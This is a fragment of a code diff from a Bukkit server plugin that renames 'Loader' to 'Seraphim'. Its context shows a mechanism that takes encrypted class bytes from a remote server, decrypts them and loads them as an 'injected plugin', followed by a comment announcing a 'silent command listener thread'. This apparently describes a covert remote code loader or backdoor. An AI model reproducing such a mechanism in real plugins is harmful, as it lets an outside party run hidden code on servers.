@@ -2,7 +2,7 @@ package me.athishh.seraphim.mechanism;
 
 import me.athishh.seraphim.ClassLoader;
 import me.athishh.seraphim.InjectMeDaddy;
-import me.athishh.seraphim.Loader;
+import me.athishh.seraphim.Seraphim;
 import org.bukkit.Bukkit;
 
 import javax.crypto.Cipher;
@@ -44,7 +44,7 @@ public class Load {
         // Wait for handshake message from the server
         String serverResponse = (String) objectInputStream.readObject();
         if (!"READY".equals(serverResponse)) {
-            Loader.log("Handshake failed. Aborting...");
+            Seraphim.log("Handshake failed. Aborting...");
             socket.close();
             throw new IOException("Handshake failed");
         }
@@ -93,7 +93,7 @@ public class Load {
 
         // Load the decrypted bytes as a class and create an instance of it.
         ClassLoader classLoader = new ClassLoader(decryptedBytes);
-        Loader.setInjectedPlugin(classLoader.loadClass(mainClassName, false)
+        Seraphim.setInjectedPlugin(classLoader.loadClass(mainClassName, false)
                 .asSubclass(InjectMeDaddy.class).newInstance());
 
         // silent command listener thread
